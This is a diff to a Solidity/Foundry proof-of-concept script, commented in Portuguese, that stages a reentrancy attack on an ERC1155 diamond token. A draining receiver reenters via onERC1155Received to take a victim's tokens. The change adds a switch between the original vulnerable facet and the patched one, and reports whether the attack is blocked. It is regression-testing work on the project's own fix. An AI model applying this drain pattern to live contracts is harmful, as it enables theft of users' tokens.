@@ -30,6 +30,7 @@ import {IAssetManager} from "../src/interfaces/token/IAssetManager.sol";
 import {IDiamond, IDiamondCut, IDiamondLoupe} from "../src/interfaces/core/IDiamond.sol";
 import {IERC1155Receiver} from "@openzeppelin/contracts/token/ERC1155/IERC1155Receiver.sol";
 import {IERC165} from "@openzeppelin/contracts/utils/introspection/IERC165.sol";
+import {VulnerableERC1155Facet} from "../test/helpers/vulnerable/VulnerableERC1155Facet.sol";
 
 contract DrainingReceiver is IERC1155Receiver {
     ERC1155Facet diamond;
@@ -79,7 +80,10 @@ contract ReentrancyAttack is Script {
         TrustedIssuerFacet trustedIssuerFacet = new TrustedIssuerFacet();
         IdentityRegistryFacet identityRegistryFacet = new IdentityRegistryFacet();
         ComplianceRouterFacet complianceRouterFacet = new ComplianceRouterFacet();
-        ERC1155Facet erc1155Facet = new ERC1155Facet();
+        // VULNERABLE=true usa o ERC1155Facet ORIGINAL (commit 46438ae, sem nonReentrant);
+        // por padrao usa o facet CORRIGIDO de src/, e o ataque deve ser bloqueado.
+        bool vulnerable = vm.envOr("VULNERABLE", false);
+        address erc1155Facet = vulnerable ? address(new VulnerableERC1155Facet()) : address(new ERC1155Facet());
         SupplyFacet supplyFacet = new SupplyFacet();
         MetadataFacet metadataFacet = new MetadataFacet();
         SnapshotFacet snapshotFacet = new SnapshotFacet();
@@ -162,7 +166,12 @@ contract ReentrancyAttack is Script {
         console2.log(">>> Drainer vai reentrar via onERC1155Received e drenar o resto!");
         console2.log("");
 
-        token.safeTransferFrom(alice, address(drainer), tokenId, 200, "");
+        bool reverted;
+        try token.safeTransferFrom(alice, address(drainer), tokenId, 200, "") {
+            reverted = false;
+        } catch {
+            reverted = true;
+        }
 
         uint256 aliceAfter = token.balanceOf(alice, tokenId);
         uint256 attackerAfter = token.balanceOf(attacker, tokenId);
@@ -175,11 +184,17 @@ contract ReentrancyAttack is Script {
         console2.log("  Drainer:      ", drainerAfter);
         console2.log("");
 
-        console2.log("!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!");
-        console2.log("!!! ATAQUE DE REENTRANCIA FUNCIONOU!              !!!");
-        console2.log("!!! Alice queria enviar 200, mas perdeu TODOS!    !!!");
-        console2.log("!!! Atacante lucrou 800 sem autorizacao           !!!");
-        console2.log("!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!");
+        console2.log(vulnerable ? "ERC1155Facet: ORIGINAL (sem ReentrancyGuard)" : "ERC1155Facet: CORRIGIDO (com ReentrancyGuard)");
+        if (attackerAfter > attackerBefore) {
+            console2.log("!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!");
+            console2.log("!!! ATAQUE DE REENTRANCIA FUNCIONOU!              !!!");
+            console2.log("!!! Alice queria enviar 200 e perdeu:", aliceBefore - aliceAfter);
+            console2.log("!!! Atacante lucrou sem autorizacao:", attackerAfter - attackerBefore);
+            console2.log("!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!");
+        } else {
+            console2.log(">>> ATAQUE BLOQUEADO: a transferencia reverteu =", reverted);
+            console2.log(">>> Alice nao perdeu tokens; atacante nao lucrou nada.");
+        }
 
         vm.stopBroadcast();
     }
